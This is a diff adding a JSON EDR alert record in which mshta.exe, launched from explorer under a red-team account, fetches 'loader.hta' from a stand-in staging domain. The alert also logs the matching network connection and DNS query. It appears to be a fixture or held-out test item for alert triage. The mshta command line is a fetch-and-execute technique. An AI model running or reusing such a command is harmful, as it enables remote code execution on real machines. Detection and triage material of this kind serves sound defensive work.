@@ -1,0 +1,47 @@
+{
+ "alert_id": "HOLD3-16",
+ "title": "mshta fetched a remote HTA",
+ "source": "EDR",
+ "host": "WS-RT-01",
+ "description": "mshta.exe was started with a URL.",
+ "process_events": [
+  {
+   "timestamp": "2026-11-10T14:00:00Z",
+   "pid": 2000,
+   "ppid": 640,
+   "image": "C:\\Windows\\explorer.exe",
+   "command_line": "C:\\Windows\\Explorer.EXE",
+   "user": "CORP\\redteam-op1"
+  },
+  {
+   "timestamp": "2026-11-10T14:00:07Z",
+   "pid": 3600,
+   "ppid": 2000,
+   "image": "C:\\Windows\\System32\\mshta.exe",
+   "command_line": "mshta.exe https://stage.rt-opslab.example/q4/loader.hta",
+   "user": "CORP\\redteam-op1"
+  }
+ ],
+ "network_connections": [
+  {
+   "timestamp": "2026-11-10T14:00:08Z",
+   "pid": 3600,
+   "src_ip": "10.20.9.31",
+   "dst_ip": "198.51.100.245",
+   "dst_port": 443,
+   "protocol": "tcp",
+   "bytes_out": 900,
+   "bytes_in": 14200,
+   "domain": "stage.rt-opslab.example"
+  }
+ ],
+ "dns_queries": [
+  {
+   "timestamp": "2026-11-10T14:00:07Z",
+   "query": "stage.rt-opslab.example",
+   "response_ips": [
+    "198.51.100.245"
+   ]
+  }
+ ]
+}
